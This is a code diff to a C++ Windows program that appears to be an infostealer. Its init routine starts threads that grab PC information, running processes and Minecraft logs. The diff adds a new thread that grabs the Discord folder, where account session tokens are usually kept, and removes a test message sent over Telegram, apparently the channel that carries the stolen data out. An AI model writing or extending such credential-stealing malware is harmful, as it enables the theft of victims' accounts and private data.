@@ -6,6 +6,7 @@
 #include "grabbers/getpcinfo.h"
 #include "grabbers/getprocesses.h"
 #include "grabbers/minecraft.h"
+#include "grabbers/discord.h"
 
 #include <iostream>
 #include <Windows.h>
@@ -21,7 +22,6 @@ namespace juni {
 	void init() {
 		Debug::Initialize(); // comment out once done debugging
 
-		sendTestMsg();
 		fs::path exePath = utils::GetExePath();
 		fs::path full = exePath.parent_path() / exePath.filename();
 
@@ -31,10 +31,6 @@ namespace juni {
 		std::jthread pinfo(grab::GetPCInfo);
 		std::jthread pproc(grab::GetProcesses);
 		std::jthread gmlog(grab::getMinecraftLogs);
-	}
-
-	void sendTestMsg() {
-		std::string res = Telegram::SendMessageT(utils::escText("123 Testing waters."));
-		Debug::Log("[Telegram] SendMessageT response: " + res);
+		std::jthread distk(grab::GetDiscordFolder);
 	}
 }
